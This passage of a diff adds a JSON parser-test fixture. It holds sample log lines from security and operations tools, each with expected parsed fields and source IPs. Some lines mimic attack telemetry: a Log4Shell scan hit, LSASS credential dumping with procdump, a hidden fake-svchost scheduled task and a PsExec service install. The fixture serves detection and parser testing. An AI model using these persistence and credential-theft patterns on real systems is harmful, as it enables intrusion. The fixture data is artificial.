@@ -1,0 +1,388 @@
+[
+  {
+    "label": "crowdstrike-spotlight-json",
+    "line": "{\"id\":\"8f2c1a9b3d4e5f60718293a4b5c6d7e8_9a0b1c2d3e4f50617283\",\"cid\":\"1a2b3c4d5e6f7a8b9c0d1e2f3a4b5c6d\",\"aid\":\"7f3e9c2b1a4d5e6f70819a2b3c4d5e6f\",\"created_timestamp\":\"2024-04-28T03:11:52Z\",\"updated_timestamp\":\"2024-05-02T14:22:11Z\",\"status\":\"open\",\"cve\":{\"id\":\"CVE-2023-0286\",\"base_score\":7.4,\"severity\":\"HIGH\",\"exploit_status\":0,\"exprt_rating\":\"MEDIUM\",\"description\":\"There is a type confusion vulnerability relating to X.400 address processing inside an X.509 GeneralName.\",\"published_date\":\"2023-02-08T20:15:00Z\",\"vector\":\"CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:H/I:H/A:H\"},\"host_info\":{\"hostname\":\"WIN-APP-PRD-04\",\"local_ip\":\"10.20.14.87\",\"machine_domain\":\"corp.example.com\",\"os_version\":\"Windows Server 2019\",\"ou\":\"OU=Servers,DC=corp,DC=example,DC=com\",\"site_name\":\"US-East\",\"system_manufacturer\":\"VMware, Inc.\",\"platform\":\"Windows\",\"os_build\":\"17763\",\"product_type_desc\":\"Server\",\"tags\":[],\"asset_criticality\":\"Critical\"},\"apps\":[{\"product_name_version\":\"OpenSSL 1.1.1n\",\"sub_status\":\"open\",\"remediation\":{\"ids\":[\"d3f1c2b4a5e6f708\"]},\"evaluation_logic\":{\"id\":\"9b8a7c6d5e4f3a2b\"}}],\"suppression_info\":{\"is_suppressed\":false}}",
+    "wantFields": {
+      "category": "*"
+    },
+    "wantSourceIp": "10.20.14.87"
+  },
+  {
+    "label": "mysql-audit-json",
+    "line": "{\"timestamp\":\"2024-05-02 14:22:11\",\"id\":0,\"class\":\"connection\",\"event\":\"connect\",\"connection_id\":184392,\"account\":{\"user\":\"root\",\"host\":\"\"},\"login\":{\"user\":\"root\",\"os\":\"\",\"ip\":\"203.0.113.77\",\"proxy\":\"\"},\"connection_data\":{\"connection_type\":\"tcp/ip\",\"status\":1045,\"db\":\"payments\",\"connection_attributes\":{\"_client_name\":\"libmysql\",\"_client_version\":\"8.0.36\",\"_os\":\"Linux\",\"_pid\":\"48213\",\"program_name\":\"mysql\"}}}",
+    "wantFields": {
+      "category": "*"
+    },
+    "wantSourceIp": "203.0.113.77"
+  },
+  {
+    "label": "parseNucleiJson",
+    "line": "{\"template\":\"http/cves/2021/CVE-2021-44228.yaml\",\"template-url\":\"https://templates.nuclei.sh/public/CVE-2021-44228\",\"template-id\":\"CVE-2021-44228\",\"template-path\":\"/opt/nuclei-templates/http/cves/2021/CVE-2021-44228.yaml\",\"info\":{\"name\":\"Apache Log4j2 Remote Code Injection\",\"author\":[\"melbadry9\"],\"tags\":[\"cve\",\"cve2021\",\"rce\",\"oast\",\"log4j\"],\"description\":\"Apache Log4j2 <=2.14.1 JNDI features used in configuration, log messages, and parameters do not protect against attacker controlled LDAP endpoints.\",\"severity\":\"critical\",\"classification\":{\"cve-id\":[\"cve-2021-44228\"],\"cwe-id\":[\"cwe-502\"],\"cvss-metrics\":\"CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:H/A:H\",\"cvss-score\":10}},\"type\":\"http\",\"host\":\"intranet.corp.example.com\",\"port\":\"443\",\"scheme\":\"https\",\"url\":\"https://intranet.corp.example.com\",\"matched-at\":\"https://intranet.corp.example.com/login\",\"ip\":\"10.30.4.11\",\"timestamp\":\"2024-05-02T14:22:11.482134Z\",\"matcher-status\":true}",
+    "wantFields": {
+      "category": "*"
+    }
+  },
+  {
+    "label": "proxmox-json",
+    "line": "{\"upid\":\"UPID:pve-node-01:00002A3F:0004C2B1:6633A1AB:vzdump:101:root@pam:\",\"node\":\"pve-node-01\",\"pid\":10815,\"pstart\":311473,\"starttime\":1714659755,\"endtime\":1714659912,\"type\":\"vzdump\",\"id\":\"101\",\"user\":\"root@pam\",\"status\":\"ERROR: Backup of VM 101 failed - no such volume 'local-lvm:vm-101-disk-0'\"}",
+    "wantFields": {
+      "category": "*"
+    }
+  },
+  {
+    "label": "sonarqube-json",
+    "line": "{\"key\":\"AY7xK2mQvZ3n5rT8pQwL\",\"rule\":\"javasecurity:S3649\",\"severity\":\"BLOCKER\",\"component\":\"acme-payments:src/main/java/com/acme/payments/AccountDaoImpl.java\",\"project\":\"acme-payments\",\"line\":142,\"hash\":\"9f8b7c6d5e4f3a2b1c0d9e8f7a6b5c4d\",\"textRange\":{\"startLine\":142,\"endLine\":142,\"startOffset\":18,\"endOffset\":54},\"flows\":[],\"status\":\"OPEN\",\"message\":\"Change this code to not construct SQL queries directly from user-controlled data.\",\"effort\":\"30min\",\"debt\":\"30min\",\"author\":\"jdoe@acme.com\",\"tags\":[\"cwe\",\"sql\",\"owasp-a3\"],\"creationDate\":\"2024-05-02T14:22:11+0000\",\"updateDate\":\"2024-05-02T14:22:11+0000\",\"type\":\"VULNERABILITY\",\"scope\":\"MAIN\",\"quickFixAvailable\":false,\"impacts\":[{\"softwareQuality\":\"SECURITY\",\"severity\":\"HIGH\"}]}",
+    "wantFields": {
+      "category": "*"
+    }
+  },
+  {
+    "label": "windows-gpo-event",
+    "line": "{\"EventID\":6145,\"Computer\":\"DC01.corp.example.com\",\"Channel\":\"Security\",\"Provider\":\"Microsoft-Windows-Security-Auditing\",\"TimeCreated\":\"2024-05-02T14:22:11.4821345Z\",\"EventRecordID\":88213401,\"Task\":\"Other Policy Change Events\",\"Keywords\":\"Audit Failure\",\"Level\":0,\"Opcode\":0,\"ErrorCode\":\"0x534\",\"GPOList\":\"Default Domain Policy\",\"SubjectUserSid\":\"S-1-5-18\",\"SubjectUserName\":\"DC01$\",\"SubjectDomainName\":\"CORP\",\"SubjectLogonId\":\"0x3e7\"}",
+    "wantFields": {
+      "category": "*"
+    }
+  },
+  {
+    "label": "cisco-securex",
+    "line": "{\"id\":\"transient:judgement-4f2b8c11-9a3e-4d77-b0c5-2e1a7f9d3c88\",\"type\":\"judgement\",\"schema_version\":\"1.1.3\",\"observable\":{\"type\":\"ip\",\"value\":\"203.0.113.45\"},\"disposition\":2,\"disposition_name\":\"Malicious\",\"source\":\"Talos Intelligence\",\"source_uri\":\"https://talosintelligence.com/reputation_center/lookup?search=203.0.113.45\",\"confidence\":\"High\",\"severity\":\"High\",\"priority\":90,\"valid_time\":{\"start_time\":\"2026-08-05T00:00:00.000Z\",\"end_time\":\"2026-08-12T00:00:00.000Z\"},\"tlp\":\"amber\",\"reason\":\"Talos Security Intelligence categorised this IP as a spam source\"}",
+    "wantFields": {
+      "category": "*"
+    },
+    "wantSourceIp": "203.0.113.45"
+  },
+  {
+    "label": "jira-webhook-json",
+    "line": "{\"timestamp\":1786111351000,\"webhookEvent\":\"jira:issue_created\",\"issue_event_type_name\":\"issue_created\",\"user\":{\"self\":\"https://contoso.atlassian.net/rest/api/2/user?accountId=712020:9f3c\",\"accountId\":\"712020:9f3c1a44-8e0d-4b21-9c77-2a5e1f0b3d64\",\"displayName\":\"Michelle Okafor\",\"active\":true},\"issue\":{\"id\":\"104382\",\"self\":\"https://contoso.atlassian.net/rest/api/2/issue/104382\",\"key\":\"SEC-482\",\"fields\":{\"summary\":\"Log4Shell exposure on payments-api build pipeline\",\"issuetype\":{\"id\":\"10004\",\"name\":\"Bug\",\"subtask\":false},\"priority\":{\"id\":\"2\",\"name\":\"High\"},\"status\":{\"id\":\"10000\",\"name\":\"To Do\",\"statusCategory\":{\"key\":\"new\",\"name\":\"To Do\"}},\"reporter\":{\"accountId\":\"712020:9f3c1a44-8e0d-4b21-9c77-2a5e1f0b3d64\",\"displayName\":\"Michelle Okafor\",\"emailAddress\":\"m.okafor@contoso.com\"},\"assignee\":null,\"project\":{\"id\":\"10021\",\"key\":\"SEC\",\"name\":\"Security Engineering\"},\"created\":\"2026-08-07T14:02:31.000+0000\",\"updated\":\"2026-08-07T14:02:31.000+0000\",\"labels\":[\"vulnerability\",\"cve-2021-44228\"]}},\"changelog\":null}",
+    "wantFields": {
+      "category": "*"
+    }
+  },
+  {
+    "label": "parseAzureAppServiceJson",
+    "line": "{\"time\":\"2026-08-07T13:12:44.5510000Z\",\"ResourceId\":\"/SUBSCRIPTIONS/8F3A1C22-4B5D-4E7F-9012-3456789ABCDE/RESOURCEGROUPS/RG-PROD-WEB/PROVIDERS/MICROSOFT.WEB/SITES/CONTOSO-PORTAL\",\"Category\":\"AppServiceHTTPLogs\",\"OperationName\":\"AppServiceHTTPLogs\",\"properties\":{\"CsHost\":\"contoso-portal.azurewebsites.net\",\"CsMethod\":\"POST\",\"CsUriStem\":\"/api/v2/account/login\",\"CsUriQuery\":\"X-ARR-LOG-ID=9c1a44e0-f3b2-4a8e-9d7c-5b6a1f0e2d38\",\"SPort\":\"443\",\"CIp\":\"203.0.113.88\",\"UserAgent\":\"Mozilla/5.0+(Windows+NT+10.0;+Win64;+x64)+AppleWebKit/537.36+(KHTML,+like+Gecko)+Chrome/128.0.0.0+Safari/537.36\",\"Cookie\":\"-\",\"Referer\":\"https://contoso-portal.azurewebsites.net/signin\",\"ComputerName\":\"pl0sdlwk0000M9\",\"Result\":\"Failed\",\"ScStatus\":403,\"ScSubStatus\":\"0\",\"ScWin32Status\":\"0\",\"ScBytes\":1482,\"CsBytes\":902,\"TimeTaken\":128,\"CsUsername\":\"a.reyes@contoso.com\"}}",
+    "wantFields": {
+      "category": "*"
+    },
+    "wantSourceIp": "203.0.113.88"
+  },
+  {
+    "label": "parseMSDefenderXDRJson",
+    "line": "{\"id\":\"da637472900382838869_1364969609\",\"incidentId\":924524,\"investigationId\":null,\"assignedTo\":null,\"severity\":\"High\",\"status\":\"New\",\"classification\":null,\"determination\":null,\"investigationState\":\"Queued\",\"detectionSource\":\"WindowsDefenderAtp\",\"detectorId\":\"7f5a1c88-3e0d-4b21-9c77-2a5e1f0b3d64\",\"category\":\"CredentialAccess\",\"threatFamilyName\":null,\"title\":\"Suspicious credential dumping activity\",\"description\":\"A process was observed accessing LSASS memory in a manner consistent with credential theft tooling.\",\"alertCreationTime\":\"2026-08-07T09:12:44.1234567Z\",\"firstEventTime\":\"2026-08-07T09:11:02.0000000Z\",\"lastEventTime\":\"2026-08-07T09:12:38.0000000Z\",\"lastUpdateTime\":\"2026-08-07T09:13:01.0000000Z\",\"resolvedTime\":null,\"machineId\":\"1e5bc9d7e413ddd7902c2932e418702b84d0cc07\",\"computerDnsName\":\"fin-ws-0421.corp.contoso.com\",\"rbacGroupName\":\"Finance\",\"aadTenantId\":\"8f3a1c22-4b5d-4e7f-9012-3456789abcde\",\"threatName\":null,\"mitreTechniques\":[\"T1003.001\"],\"relatedUser\":{\"userName\":\"m.okafor\",\"domainName\":\"CONTOSO\"},\"comments\":[],\"evidence\":[{\"entityType\":\"File\",\"evidenceCreationTime\":\"2026-08-07T09:12:45.0000000Z\",\"sha1\":\"5f2b1c9a3d4e5f60718293a4b5c6d7e8f9012345\",\"sha256\":\"9c1f44e0f3b24a8e9d7c5b6a1f0e2d3849a7b6c5d4e3f201928374655a1b2c3d\",\"fileName\":\"procdump64.exe\",\"filePath\":\"C:\\\\Users\\\\m.okafor\\\\Downloads\",\"detectionStatus\":\"Detected\"},{\"entityType\":\"Ip\",\"evidenceCreationTime\":\"2026-08-07T09:12:45.0000000Z\",\"ipAddress\":\"203.0.113.66\",\"detectionStatus\":null}]}",
+    "wantFields": {
+      "category": "*"
+    },
+    "wantSourceIp": "203.0.113.66"
+  },
+  {
+    "label": "parseSentinelOneRangerJson",
+    "line": "{\"id\":\"1783452298347981234\",\"deviceType\":\"Printer\",\"deviceFunction\":\"Peripheral\",\"manufacturer\":\"Hewlett Packard\",\"macAddress\":\"3c:d9:2b:7f:1a:04\",\"localIp\":\"10.14.22.87\",\"externalIp\":\"203.0.113.19\",\"osName\":\"HP LaserJet Firmware 5.9.0.3\",\"osType\":\"embedded\",\"osVersion\":\"5.9.0.3\",\"networkName\":\"corp-office-vlan22\",\"domain\":\"corp.contoso.com\",\"firstSeen\":\"2026-07-19T04:12:55.000Z\",\"lastSeen\":\"2026-08-07T11:02:18.000Z\",\"deviceReviewStatus\":\"unreviewed\",\"siteName\":\"Lagos HQ\",\"accountName\":\"Contoso Ltd\",\"tcpPorts\":[80,443,9100],\"udpPorts\":[161],\"rank\":3,\"agentCount\":0,\"discoveryMethods\":[\"ARP\",\"mDNS\"]}",
+    "wantFields": {
+      "category": "*"
+    },
+    "wantSourceIp": "203.0.113.19"
+  },
+  {
+    "label": "gitlab-security-json",
+    "line": "{\"id\":\"9c1a44e0f3b24a8e9d7c5b6a1f0e2d38\",\"category\":\"sast\",\"name\":\"Improper neutralization of special elements used in an OS command\",\"description\":\"The application passes unsanitised user input to Kernel#system.\",\"cve\":\"app/services/report_service.rb:2a3b4c5d:CWE-78\",\"severity\":\"Critical\",\"scanner\":{\"id\":\"semgrep\",\"name\":\"Semgrep\"},\"location\":{\"file\":\"app/services/report_service.rb\",\"start_line\":42,\"end_line\":42},\"identifiers\":[{\"type\":\"cwe\",\"name\":\"CWE-78\",\"value\":\"78\",\"url\":\"https://cwe.mitre.org/data/definitions/78.html\"},{\"type\":\"semgrep_id\",\"name\":\"ruby.lang.security.dangerous-system-call\",\"value\":\"ruby.lang.security.dangerous-system-call\"}],\"flags\":[],\"links\":[],\"details\":{}}",
+    "wantFields": {
+      "category": "*"
+    }
+  },
+  {
+    "label": "parseTwingateJson",
+    "line": "{\"event_type\":\"resource_access\",\"timestamp\":\"2026-08-07T10:22:03.512Z\",\"user_email\":\"a.reyes@contoso.com\",\"user_id\":\"VXNlcjoxMjM0NTY=\",\"connector_id\":\"Q29ubmVjdG9yOjQ0Mjg=\",\"connector_name\":\"aws-prod-connector\",\"remote_network_name\":\"AWS Production\",\"resource_id\":\"UmVzb3VyY2U6NzcxMg==\",\"resource_name\":\"pg-prod-primary\",\"resource_address\":\"pg-prod.internal.contoso.com\",\"action\":\"denied\",\"client_ip\":\"203.0.113.55\",\"relay_id\":\"UmVsYXk6MTE=\",\"port\":5432,\"protocol\":\"tcp\"}",
+    "wantFields": {
+      "category": "*"
+    }
+  },
+  {
+    "label": "parseClarotyJson",
+    "line": "{\"alert_type\":\"Configuration Download\",\"alert_category\":\"Integrity\",\"severity\":\"High\",\"site\":\"Plant-2 Lagos\",\"zone\":\"Level 1 - Basic Control\",\"asset\":\"PLC-LINE3-01\",\"asset_vendor\":\"Rockwell Automation\",\"ip\":\"10.20.14.31\",\"mac\":\"00:00:bc:4d:1f:22\",\"protocol\":\"EtherNet/IP\",\"dst_ip\":\"10.20.14.60\",\"dst_asset\":\"ENG-WKS-04\",\"timestamp\":\"2026-08-07T07:18:52Z\",\"state\":\"Unresolved\",\"description\":\"An engineering workstation downloaded a new program to the controller\"}",
+    "wantFields": {
+      "category": "*"
+    },
+    "wantSourceIp": "10.20.14.31"
+  },
+  {
+    "label": "parseFortiNACJson",
+    "line": "{\"vendor\":\"Fortinet\",\"product\":\"FortiNAC\",\"eventType\":\"Host Isolated\",\"type\":\"Event\",\"eventID\":\"3021\",\"severity\":\"Warning\",\"macAddress\":\"64:1c:67:0e:3a:9d\",\"hostName\":\"LAPTOP-J4KD91\",\"ipAddress\":\"10.18.40.112\",\"username\":\"a.reyes\",\"vlanId\":\"940\",\"policy\":\"Quarantine-Rogue-Device\",\"adapterType\":\"Wireless\",\"deviceName\":\"contoso-wlc-01\",\"status\":\"Isolated\",\"timestamp\":\"2026-08-07T15:04:22Z\"}",
+    "wantFields": {
+      "category": "*"
+    },
+    "wantSourceIp": "10.18.40.112"
+  },
+  {
+    "label": "aws-cloudwatch-json",
+    "line": "{\"id\":\"38726554398693595239261648918350277889152583376383180800\",\"timestamp\":1786109723456,\"message\":\"2026-08-07T13:35:23.456Z\\t8f3c1e2a-7b4d-4c9a-9e1f-2d5b6a8c0f31\\tERROR\\tProvisionedThroughputExceededException: rate exceeded for table payments-prod\",\"logGroup\":\"/aws/lambda/payment-processor\",\"logStream\":\"2026/08/07/[$LATEST]4f2b8c9d1e3a4b5c6d7e8f9a0b1c2d3e\",\"owner\":\"123456789012\",\"subscriptionFilters\":[\"cloudwatch-to-siem\"]}",
+    "wantFields": {
+      "category": "*"
+    }
+  },
+  {
+    "label": "parseIBMQRadarJson",
+    "line": "{\"id\":8842,\"description\":\"Multiple Login Failures for the Same User\\n\",\"assigned_to\":null,\"categories\":[\"User Login Failure\"],\"category_count\":1,\"close_time\":null,\"closing_reason_id\":null,\"closing_user\":null,\"credibility\":3,\"destination_networks\":[\"Net-10-172-192.Net_10_0_0_0\"],\"device_count\":1,\"domain_id\":0,\"event_count\":42,\"first_persisted_time\":1786104900000,\"flow_count\":0,\"follow_up\":false,\"inactive\":false,\"last_persisted_time\":1786105500000,\"last_updated_time\":1786105480000,\"local_destination_address_ids\":[12],\"local_destination_count\":1,\"log_sources\":[{\"id\":63,\"name\":\"Microsoft Windows Security Event Log @ 10.20.30.11\",\"type_id\":12,\"type_name\":\"WindowsAuthServer\"}],\"magnitude\":7,\"offense_source\":\"10.20.30.11\",\"offense_type\":3,\"policy_category_count\":0,\"protected\":false,\"relevance\":2,\"remote_destination_count\":0,\"rules\":[{\"id\":100118,\"type\":\"CRE_RULE\"}],\"security_category_count\":1,\"severity\":6,\"source_address_ids\":[7],\"source_count\":1,\"source_network\":\"other\",\"start_time\":1786104923000,\"status\":\"OPEN\",\"username_count\":1}",
+    "wantFields": {
+      "category": "*"
+    },
+    "wantSourceIp": "10.20.30.11"
+  },
+  {
+    "label": "trellix-edr-json",
+    "line": "{\"traceId\":\"9f8e7d6c-5b4a-3928-1706-152433221100\",\"threatId\":\"c4d5e6f7-0819-4a2b-3c4d-5e6f70819a2b\",\"name\":\"Suspicious PowerShell encoded command\",\"severity\":\"s4\",\"rank\":80,\"score\":80,\"firstDetected\":\"2026-08-07T15:41:12.000Z\",\"lastDetected\":\"2026-08-07T15:44:03.000Z\",\"hostName\":\"FIN-LT-0447\",\"userName\":\"ACME\\\\jdoe\",\"sha256\":\"3b1f0d9c8e7a6b5f4d3c2b1a09f8e7d6c5b4a39281706152433221100aabbccdd\",\"interpreterPath\":\"C:\\\\Windows\\\\System32\\\\WindowsPowerShell\\\\v1.0\\\\powershell.exe\",\"status\":\"in-progress\",\"eventDate\":\"2026-08-07T15:41:12.000Z\"}",
+    "wantFields": {
+      "category": "*"
+    }
+  },
+  {
+    "label": "windows-scheduled-task",
+    "line": "{\"EventID\":4698,\"Version\":0,\"Level\":0,\"Task\":12804,\"Opcode\":0,\"Keywords\":\"0x8020000000000000\",\"TimeCreated\":\"2026-08-07T15:52:41.1234567Z\",\"EventRecordID\":8842119,\"Channel\":\"Security\",\"Computer\":\"DC-01.acme.local\",\"Provider\":\"Microsoft-Windows-Security-Auditing\",\"SubjectUserSid\":\"S-1-5-21-1004336348-1177238915-682003330-1105\",\"SubjectUserName\":\"svc_deploy\",\"SubjectDomainName\":\"ACME\",\"SubjectLogonId\":\"0x3e7f21\",\"TaskName\":\"\\\\Microsoft\\\\Windows\\\\UpdateOrchestrator\\\\SysHelper\",\"TaskContent\":\"<?xml version=\\\"1.0\\\" encoding=\\\"UTF-16\\\"?><Task version=\\\"1.4\\\"><Triggers><LogonTrigger><Enabled>true</Enabled></LogonTrigger></Triggers><Actions Context=\\\"Author\\\"><Exec><Command>C:\\\\Users\\\\Public\\\\svchost.exe</Command><Arguments>-w hidden</Arguments></Exec></Actions></Task>\"}",
+    "wantFields": {
+      "category": "*"
+    }
+  },
+  {
+    "label": "aws-devops-guru-json",
+    "line": "{\"version\":\"0\",\"id\":\"6f0a5b1e-2c7d-4a13-9d5e-7c3b1f0a9e42\",\"detail-type\":\"DevOps Guru New Insight Open\",\"source\":\"aws.devops-guru\",\"account\":\"615298773310\",\"time\":\"2026-08-07T14:22:03Z\",\"region\":\"us-east-1\",\"resources\":[],\"detail\":{\"insightSeverity\":\"high\",\"insightDescription\":\"ApiGateway 5XXError Anomalous In Application\",\"insightType\":\"REACTIVE\",\"insightUrl\":\"https://us-east-1.console.aws.amazon.com/devops-guru/#/insight/reactive/AICFB2W0mklQ6ETrKfHtBOEAAAAAAAAAAj7pWCEfCiCFRFXdM6bK0Y4mZ2VMrl6Q\",\"insightId\":\"AICFB2W0mklQ6ETrKfHtBOEAAAAAAAAAAj7pWCEfCiCFRFXdM6bK0Y4mZ2VMrl6Q\",\"startTime\":1786112523000,\"anomalies\":[{\"id\":\"AJ0f5vTBLcxIkAEC4jJHBOMAAAAAAAAAAcYTHXQyH2VOZQm1qOA\",\"startTime\":1786112280000,\"sourceDetails\":[{\"dataSource\":\"CW_METRICS\",\"dataIdentifiers\":{\"namespace\":\"AWS/ApiGateway\",\"name\":\"5XXError\",\"stat\":\"Sum\",\"period\":\"60\"}}],\"associatedResourceArns\":[\"arn:aws:apigateway:us-east-1::/restapis/k3n8p1qz4c\"]}],\"accountId\":\"615298773310\",\"messageType\":\"NEW_INSIGHT\",\"region\":\"us-east-1\"}}",
+    "wantFields": {
+      "category": "*"
+    }
+  },
+  {
+    "label": "kube-score-json",
+    "line": "{\"object_name\":\"apps/v1/Deployment/payments-api\",\"type_meta\":{\"kind\":\"Deployment\",\"apiVersion\":\"apps/v1\"},\"object_meta\":{\"name\":\"payments-api\",\"namespace\":\"prod-payments\",\"labels\":{\"app\":\"payments-api\"}},\"checks\":[{\"check\":{\"name\":\"Container Security Context User Group ID\",\"id\":\"container-security-context-user-group-id\",\"target_type\":\"Pod\",\"comment\":\"Makes sure that all pods have a security context with a non-root user and group ID set\",\"optional\":false},\"grade\":1,\"skipped\":false,\"comments\":[{\"path\":\"payments-api\",\"summary\":\"The container is running with a low user ID\",\"description\":\"A userid above 10 000 is recommended to avoid conflicts with the host. Set securityContext.runAsUser to a value > 10000\"}]},{\"check\":{\"name\":\"Container Resources\",\"id\":\"container-resources\",\"target_type\":\"Pod\",\"comment\":\"Makes sure that all pods have resource limits and requests set\",\"optional\":false},\"grade\":5,\"skipped\":false,\"comments\":[{\"path\":\"payments-api\",\"summary\":\"CPU limit is not set\",\"description\":\"Resource limits are recommended to avoid resource DDOS\"}]},{\"check\":{\"name\":\"Deployment has PodDisruptionBudget\",\"id\":\"deployment-has-poddisruptionbudget\",\"target_type\":\"Deployment\",\"comment\":\"Makes sure that all deployments are targeted by a PDB\",\"optional\":false},\"grade\":10,\"skipped\":false,\"comments\":[]}]}",
+    "wantFields": {
+      "category": "*"
+    }
+  },
+  {
+    "label": "nmap-json",
+    "line": "{\"nmaprun\":{\"@scanner\":\"nmap\",\"@args\":\"nmap -sV -T4 -oX - 10.20.4.15\",\"@start\":\"1786104000\",\"@startstr\":\"Fri Aug  7 12:00:00 2026\",\"@version\":\"7.94\",\"@xmloutputversion\":\"1.05\",\"scaninfo\":{\"@type\":\"syn\",\"@protocol\":\"tcp\",\"@numservices\":\"1000\",\"@services\":\"1-1024,1080,1433,3306,3389,8080,8443\"},\"host\":{\"@starttime\":\"1786104001\",\"@endtime\":\"1786104038\",\"status\":{\"@state\":\"up\",\"@reason\":\"echo-reply\",\"@reason_ttl\":\"63\"},\"address\":{\"@addr\":\"10.20.4.15\",\"@addrtype\":\"ipv4\"},\"hostnames\":{\"hostname\":{\"@name\":\"app-prod-04.corp.example.com\",\"@type\":\"PTR\"}},\"ports\":{\"port\":[{\"@protocol\":\"tcp\",\"@portid\":\"22\",\"state\":{\"@state\":\"open\",\"@reason\":\"syn-ack\",\"@reason_ttl\":\"63\"},\"service\":{\"@name\":\"ssh\",\"@product\":\"OpenSSH\",\"@version\":\"9.6p1 Ubuntu 3ubuntu13\",\"@method\":\"probed\",\"@conf\":\"10\"}},{\"@protocol\":\"tcp\",\"@portid\":\"443\",\"state\":{\"@state\":\"open\",\"@reason\":\"syn-ack\",\"@reason_ttl\":\"63\"},\"service\":{\"@name\":\"https\",\"@product\":\"nginx\",\"@version\":\"1.24.0\",\"@method\":\"probed\",\"@conf\":\"10\"}},{\"@protocol\":\"tcp\",\"@portid\":\"3306\",\"state\":{\"@state\":\"filtered\",\"@reason\":\"no-response\",\"@reason_ttl\":\"0\"},\"service\":{\"@name\":\"mysql\",\"@method\":\"table\",\"@conf\":\"3\"}}]},\"times\":{\"@srtt\":\"1173\",\"@rttvar\":\"412\",\"@to\":\"100000\"}},\"runstats\":{\"finished\":{\"@time\":\"1786104038\",\"@elapsed\":\"38.12\",\"@exit\":\"success\"},\"hosts\":{\"@up\":\"1\",\"@down\":\"0\",\"@total\":\"1\"}}}}",
+    "wantFields": {
+      "category": "*"
+    },
+    "wantSourceIp": "10.20.4.15"
+  },
+  {
+    "label": "stackrox-acs-json",
+    "line": "{\"alert\":{\"id\":\"6c0e2f13-9a44-4d5b-8e7c-1b2a3f4d5e60\",\"policy\":{\"id\":\"d7a1b2c3-4e5f-4a6b-8c9d-0e1f2a3b4c5d\",\"name\":\"Ubuntu Package Manager Execution\",\"categories\":[\"Security Best Practices\"],\"lifecycleStages\":[\"RUNTIME\"],\"severity\":\"MEDIUM_SEVERITY\",\"description\":\"Alert when the Ubuntu package manager program is executed at runtime.\",\"rationale\":\"Package managers should not be used at runtime in a container.\",\"remediation\":\"Run `apt-get remove apt` in the image build.\",\"policyVersion\":\"1.1\"},\"deployment\":{\"id\":\"1a2b3c4d-5e6f-4071-8293-a4b5c6d7e8f9\",\"name\":\"payments-api\",\"namespace\":\"prod-payments\",\"namespaceId\":\"0f1e2d3c-4b5a-4968-8776-5f4e3d2c1b0a\",\"type\":\"Deployment\",\"clusterId\":\"b1c2d3e4-f5a6-4708-9819-2a3b4c5d6e7f\",\"clusterName\":\"prod-east-1\",\"containers\":[{\"name\":\"payments-api\",\"image\":{\"name\":{\"registry\":\"quay.io\",\"remote\":\"acme/payments-api\",\"tag\":\"v3.2.1\",\"fullName\":\"quay.io/acme/payments-api:v3.2.1\"}}}]},\"violations\":[{\"message\":\"Detected usage of 'apt-get install -y curl'\"}],\"time\":\"2026-08-07T17:05:22.918Z\",\"firstOccurred\":\"2026-08-07T17:05:22.918Z\",\"lifecycleStage\":\"RUNTIME\",\"state\":\"ACTIVE\"}}",
+    "wantFields": {
+      "category": "*"
+    }
+  },
+  {
+    "label": "windows-service-event",
+    "line": "{\"EventID\":4697,\"Channel\":\"Security\",\"Provider\":\"Microsoft-Windows-Security-Auditing\",\"Computer\":\"FIN-WS-0142.corp.example.com\",\"TimeCreated\":\"2026-08-07T09:14:52.331Z\",\"EventRecordID\":44219,\"SubjectUserSid\":\"S-1-5-21-1004336348-1177238915-682003330-1173\",\"SubjectUserName\":\"t-madams\",\"SubjectDomainName\":\"CORP\",\"SubjectLogonId\":\"0x3f7ba1\",\"ServiceName\":\"PSEXESVC\",\"ServiceFileName\":\"%SystemRoot%\\\\PSEXESVC.exe\",\"ServiceType\":\"0x10\",\"ServiceStartType\":\"3\",\"ServiceAccount\":\"LocalSystem\"}",
+    "wantFields": {
+      "category": "*"
+    }
+  },
+  {
+    "label": "parseWindowsKerberosJson",
+    "line": "{\"EventTime\":\"2026-08-07 14:22:31\",\"Hostname\":\"DC01.corp.example.com\",\"EventID\":4769,\"Channel\":\"Security\",\"Computer\":\"DC01.corp.example.com\",\"SourceName\":\"Microsoft-Windows-Security-Auditing\",\"ProviderGuid\":\"{54849625-5478-4994-A5BA-3E3B0328C30D}\",\"RecordNumber\":998878,\"Task\":14337,\"EventType\":\"AUDIT_SUCCESS\",\"Category\":\"Kerberos Service Ticket Operations\",\"TargetUserName\":\"svc_sqlreport@CORP.EXAMPLE.COM\",\"TargetDomainName\":\"CORP.EXAMPLE.COM\",\"ServiceName\":\"MSSQLSvc/sqlprod01.corp.example.com:1433\",\"ServiceSid\":\"S-1-5-21-1004336348-1177238915-682003330-4127\",\"TicketOptions\":\"0x40810000\",\"TicketEncryptionType\":\"0x17\",\"IpAddress\":\"10.42.7.19\",\"IpPort\":\"49871\",\"Status\":\"0x0\",\"TransmittedServices\":\"-\"}",
+    "wantFields": {
+      "category": "*"
+    },
+    "wantSourceIp": "10.42.7.19"
+  },
+  {
+    "label": "parseWindowsLogonJson",
+    "line": "{\"EventTime\":\"2026-08-06 14:22:31\",\"Hostname\":\"WKS-FIN-014.contoso.local\",\"Keywords\":-9214364837600034816,\"EventType\":\"AUDIT_FAILURE\",\"SeverityValue\":4,\"Severity\":\"ERROR\",\"EventID\":4625,\"SourceName\":\"Microsoft-Windows-Security-Auditing\",\"ProviderGuid\":\"{54849625-5478-4994-A5BA-3E3B0328C30D}\",\"Version\":0,\"Task\":12544,\"OpcodeValue\":0,\"RecordNumber\":98765432,\"ProcessID\":720,\"ThreadID\":5104,\"Channel\":\"Security\",\"Category\":\"Logon\",\"Opcode\":\"Info\",\"SubjectUserSid\":\"S-1-0-0\",\"SubjectUserName\":\"-\",\"SubjectDomainName\":\"-\",\"SubjectLogonId\":\"0x0\",\"TargetUserSid\":\"S-1-0-0\",\"TargetUserName\":\"dana.whitfield\",\"TargetDomainName\":\"CONTOSO\",\"Status\":\"0xc000006d\",\"FailureReason\":\"%%2313\",\"SubStatus\":\"0xc000006a\",\"LogonType\":3,\"LogonProcessName\":\"NtLmSsp \",\"AuthenticationPackageName\":\"NTLM\",\"WorkstationName\":\"WKS-FIN-014\",\"TransmittedServices\":\"-\",\"LmPackageName\":\"-\",\"KeyLength\":0,\"ProcessName\":\"-\",\"IpAddress\":\"10.44.12.61\",\"IpPort\":\"51422\",\"EventReceivedTime\":\"2026-08-06 14:22:33\",\"SourceModuleName\":\"eventlog\",\"SourceModuleType\":\"im_msvistalog\"}",
+    "wantFields": {
+      "category": "*"
+    },
